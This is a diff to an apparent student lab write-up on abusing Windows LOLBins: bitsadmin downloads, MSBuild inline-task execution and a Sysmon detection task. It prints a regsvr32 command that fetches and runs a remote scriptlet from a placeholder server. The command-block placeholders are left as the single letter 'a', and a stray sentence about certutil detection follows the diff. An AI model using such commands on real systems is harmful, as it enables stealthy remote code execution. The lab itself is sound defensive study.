@@ -415,6 +415,47 @@ MSBuild is a signed Microsoft build tool that ships with .NET, so it's allowlist
 ````
 del C:\temp\demo.xml
 ````
+**Questions to Answer:**
+
+1. Which LOLBin can download files without triggering typical firewall alerts?
+* In my testing, **bitsadmin /transfer** completed successfully, and the output showed **STATE: ACKNOWLEDGED**, **1/1 files**, **22/22 bytes (100%)**, and **Transfer complete**, with the downloaded file containing "Microsoft Connect Test."
+2. How can regsvr32.exe execute code without writing files to disk?
+* By pointing /i: toward a URL instead of a local path (regsvr32 /s /n /u /i:http://server/demo.sct scrobj.dll), that way regsvr32 fetches the scriptlet and executes it entirely in memory, so nothing ever touches disk.
+3. Why is msbuild.exe dangerous in environments with .NET installed?
+* Because it will compile and run arbitrary code through a trusted, signed Microsoft binary. There is no separate compiler or malicious executable required. My screenshot demonstrates this directly: I ran **MSBuild.exe C:\temp\demo.xml** on a project file containing an inline **CodeTaskFactory** task, and the output shows the Build Engine loading.
+
+
+***
+***
+
+## Task 4: LOLBin Detection and Threat Report
+##### Objective: Build detection capabilities for LOLBin abuse and write a threat intelligence report based on your findings.
+
+### Part A: Detection 
+1. Download and install Sysmon. Use the Sysmon XML configuration file from SwiftOnSecurity as a default configuration for what to log.
+* Commands:
+````
+bitsadmin /transfer sysmon /download /priority normal "https://download.sysinternals.com/files/Sysmon.zip" "C:\temp\Sysmon.zip"
+````
+
+````
+Expand-Archive C:\temp\Sysmon.zip C:\temp\Sysmon
+````
+
+* Outputs:
+<img width="729" height="199" alt="image" src="https://github.com/user-attachments/assets/dc2a861e-4779-4f1e-bc38-aabf7d895d4e" />
+
+* More Commands:
+````
+a
+````
+
+````
+a
+````
+
+2. Execute at least 5 of your LOLBins and show their execution in the Sysmon logs
+
 
 
 That's a useful detection artifact for Task 4: those fake certificate headers around non-certificate data are a tell-tale sign of certutil being abused to encode a payload:
